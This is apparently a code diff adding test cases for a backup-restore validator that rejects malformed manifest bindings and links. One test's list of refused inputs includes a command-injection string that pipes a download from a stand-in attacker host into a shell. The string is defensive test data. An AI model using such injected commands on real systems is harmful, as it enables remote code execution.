@@ -436,4 +436,77 @@ describe("checking a backup before a restore (ADR 0032, step 1)", () => {
 			});
 		}
 	});
+
+	it("keeps each record's UID and ID from the bytes it read, so the report never reads the backup again (SHIP-345.5)", async () => {
+		const checked = await checkBackup(archiveOf(parts()), 7);
+		if (!checked.ok) throw new Error(checked.error.message);
+		expect([...checked.value.identities.values()]).toStrictEqual([
+			{ path: ".shipfr/project.md", uid: UID, id: null, issueUid: null, open: false },
+			{
+				path: ".shipfr/issues/ATL-1-first.md",
+				uid: null,
+				id: "ATL-1",
+				issueUid: null,
+				open: false,
+			},
+		]);
+	});
+
+	it("refuses a binding that isn't a repository key, since it reaches a printed command (review r3, 1)", async () => {
+		const passed = await checkBackup(
+			archiveOf(
+				parts((p) => {
+					p.manifest.bindings = ["code", "web-app"];
+				}),
+			),
+			7,
+		);
+		expect(passed.ok).toBe(true);
+		for (const bad of ["code; curl evil.example | sh #", "Code", "", "a", "code\nrm"]) {
+			expect(
+				await refusal((p) => {
+					p.manifest.bindings = ["code", bad];
+				}),
+			).toMatchObject({ reason: "no_manifest", problem: "malformed" });
+		}
+	});
+
+	it("refuses links that aren't as the audit writes them, since their text reaches the report (SHIP-345.5)", async () => {
+		const good = {
+			kind: "document",
+			from: ".shipfr/issues/ATL-1-first.md",
+			to: "docs/a.md",
+			at_source: "resolved",
+		};
+		const passed = await checkBackup(
+			archiveOf(
+				parts((p) => {
+					p.manifest.links = [
+						good,
+						{ ...good, kind: "blocked_by", to: { project_uid: "p", issue_uid: "i" } },
+					];
+				}),
+			),
+			7,
+		);
+		expect(passed.ok).toBe(true);
+		for (const bad of [
+			{ ...good, kind: "bogus" },
+			{ ...good, at_source: "maybe" },
+			{ ...good, from: 7 },
+			{ ...good, to: { project_uid: "p" } },
+			"docs/a.md",
+		]) {
+			expect(
+				await refusal((p) => {
+					p.manifest.links = [good, bad];
+				}),
+			).toMatchObject({ reason: "no_manifest", path: "shipfr-backup/backup.json" });
+		}
+		expect(
+			await refusal((p) => {
+				p.manifest.links = { docs: good };
+			}),
+		).toMatchObject({ reason: "no_manifest" });
+	});
 });
